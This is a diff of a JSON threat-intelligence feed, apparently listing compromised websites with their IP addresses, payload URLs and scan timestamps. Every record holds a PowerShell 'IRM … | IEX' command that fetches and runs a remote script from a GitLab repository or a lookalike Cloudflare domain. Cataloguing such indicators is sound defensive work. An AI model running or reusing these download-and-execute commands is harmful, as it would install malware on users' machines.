@@ -1,5 +1,95 @@
 [
   {
+    "UrlDomain": "www.casalivecz.it",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.53"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8yoyu0m2f0omlhspyafa1",
+    "ScannedAt": "2026-12-14T12:26:44.551000+00:00"
+  },
+  {
+    "UrlDomain": "aemt.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "162.241.61.238"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8rrmh0lpi0omlnxak9ngw",
+    "ScannedAt": "2026-12-14T12:21:21.400000+00:00"
+  },
+  {
+    "UrlDomain": "www.duamedica.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.29"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8k5ap0ldx0omlazio98sv",
+    "ScannedAt": "2026-12-14T12:15:25.902000+00:00"
+  },
+  {
+    "UrlDomain": "www.torrebarone.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.59"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxn8ivhf0l8a0omlyx0khfmr",
+    "ScannedAt": "2026-12-14T12:14:26.582000+00:00"
+  },
+  {
     "UrlDomain": "www.matteoseriolostudio.it",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -8772,33 +8862,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxg73qtu02dl0oml5lniyqsm",
     "ScannedAt": "2026-12-09T14:00:17.864000+00:00"
-  },
-  {
-    "UrlDomain": "princessdelivery.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/b9a90f8b04dcafc7"
-    ],
-    "IP": [
-      "192.232.216.115"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29946974",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&_v=29946974",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/b9a90f8b04dcafc7"
-    ],
-    "ReportId": "cmxg3bp7q024o0omlox6k16vn",
-    "ScannedAt": "2026-12-09T12:14:30.579000+00:00"
   }
 ]
